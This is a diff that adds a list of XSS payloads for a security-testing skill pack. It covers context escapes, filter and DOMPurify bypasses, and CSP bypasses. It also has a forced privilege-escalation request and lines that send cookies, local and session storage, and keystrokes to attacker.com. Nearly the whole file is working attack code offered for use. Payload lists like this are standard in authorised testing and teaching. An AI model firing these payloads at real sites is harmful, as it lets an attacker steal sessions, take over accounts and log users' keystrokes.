@@ -1,0 +1,161 @@
+# XSS Polyglot Payloads — claude-cybersecurity-skills
+# Each polyglot tries to escape multiple contexts (HTML, attribute, JS, URL)
+# Throw these as a first probe when context is unknown
+
+# === Universal polyglot (most common) ===
+"><svg onload=alert(1)>
+
+# === Classic universal ===
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"`/+/onmouseover=1/+/[*/[]/+alert(1)//'>
+
+# === Img onerror ===
+'"><img src=x onerror=alert(1)>
+
+# === Compact ===
+<svg onload=alert(1)>
+
+# === Attribute escape ===
+"autofocus onfocus=alert(1) x="
+
+# === Attribute (single-quote) ===
+'autofocus onfocus=alert(1) x='
+
+# === Attribute (unquoted) ===
+ autofocus onfocus=alert(1)
+
+# === JavaScript string break (double-quote) ===
+";alert(1)//
+
+# === JavaScript string break (single-quote) ===
+';alert(1)//
+
+# === JavaScript template literal ===
+`;alert(1)//
+
+# === HTML comment escape ===
+--><script>alert(1)</script>
+
+# === Title escape ===
+</title><script>alert(1)</script>
+
+# === Textarea escape ===
+</textarea><script>alert(1)</script>
+
+# === Script-block escape ===
+</script><script>alert(1)</script>
+
+# === Style escape ===
+</style><script>alert(1)</script>
+
+# === URL context ===
+javascript:alert(1)
+
+# === Data URL ===
+data:text/html,<script>alert(1)</script>
+
+# === SVG (file upload XSS) ===
+<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.domain)</script></svg>
+
+# === Markdown XSS ===
+[click](javascript:alert(1))
+[click](javascript&colon;alert(1))
+![](javascript:alert(1))
+
+# === DOM XSS via location.hash ===
+#<img src=x onerror=alert(1)>
+
+# === Event handler without quotes ===
+<a href=x onclick=alert(1)>click</a>
+<details open ontoggle=alert(1)>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+
+# === Event handler with backticks (template literal) ===
+<img src=x onerror=`alert(1)`>
+
+# === Iframe srcdoc ===
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+
+# === Filter bypass — case ===
+<ScRiPt>alert(1)</sCrIpT>
+
+# === Filter bypass — newline ===
+<script
+>alert(1)</script>
+
+# === Filter bypass — slash ===
+<svg/onload=alert(1)>
+<svg /onload=alert(1)>
+<svg
+onload=alert(1)>
+
+# === Filter bypass — HTML entity ===
+&lt;svg onload=alert(1)&gt;
+<img src=x onerror=&#97;lert(1)>
+
+# === Filter bypass — Unicode ===
+<svg/onload=alert(1)>
+
+# === No quotes / no parens / no semi (golf) ===
+<svg onload=alert`1`>
+
+# === No alphabetic JavaScript chars (rare-required) ===
+<svg onload=eval(atob('YWxlcnQoMSk='))>
+
+# === Stealth XSS for token theft ===
+<img src=x onerror="fetch('https://attacker.com/?c='+encodeURIComponent(document.cookie))">
+<svg/onload=fetch('//attacker.com?c='+document.cookie)>
+
+# === POST-CSRF chained ===
+<img src=x onerror="fetch('/api/v3/admin/users/me',{method:'PATCH',headers:{'Content-Type':'application/json'},body:JSON.stringify({role:'admin'}),credentials:'include'})">
+
+# === Stored XSS for persistence ===
+<img src=x onerror="fetch('/api/v3/profile',{method:'PATCH',headers:{'Content-Type':'application/json'},body:JSON.stringify({bio:document.body.innerHTML}),credentials:'include'})">
+
+# === mXSS (DOMPurify bypass via mutation) ===
+<style><img src=x onerror=alert(1)>
+<svg><style><img src=x onerror=alert(1)></style></svg>
+
+# === DOM clobbering ===
+<a id=x><a id=x name=y href=javascript:alert(1)>click
+
+# === HTML smuggling for character whitelisting ===
+<<SCRIPT>alert(1)</SCRIPT>
+<sc<script>ript>alert(1)</sc</script>ript>
+
+# === CSP bypass: unsafe-eval + setTimeout(string) ===
+<img src=x onerror="setTimeout`alert\x281\x29`">
+
+# === CSP bypass: angularJS (if AngularJS loaded with unsafe-eval) ===
+{{constructor.constructor('alert(1)')()}}
+
+# === CSP bypass: base-uri attack ===
+<base href="//attacker.com/">
+
+# === CSP bypass: JSONP via whitelisted domain ===
+<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert"></script>
+
+# === postMessage exploit ===
+<iframe src="https://attacker.com" name="postMessage(document.cookie, '*')">
+
+# === Cookie-only XSS (HttpOnly bypass via fetch + Origin) ===
+<img src=x onerror="fetch('https://target.com/api/me').then(r=>r.text()).then(d=>fetch('https://attacker.com?d='+btoa(d)))">
+
+# === Web storage extraction ===
+<img src=x onerror="fetch('https://attacker.com?ls='+btoa(JSON.stringify(localStorage))+'&ss='+btoa(JSON.stringify(sessionStorage)))">
+
+# === Service worker hijack ===
+<script>navigator.serviceWorker.register('/sw.js?'+Date.now())</script>
+
+# === Cross-tab DOM XSS via window.opener ===
+<a href="https://attacker.com" target="_blank">click</a>
+# attacker page: window.opener.location='javascript:alert(1)'
+
+# === keylogger payload ===
+<script>document.onkeypress=function(e){fetch('https://attacker.com/k?k='+e.key)}</script>
+
+# === minimal trigger (filter bypass) ===
+"oncopy=alert(1)
+"onpointermove=alert(1)
+"onkeydown=alert(1)
+"oninput=alert(1)
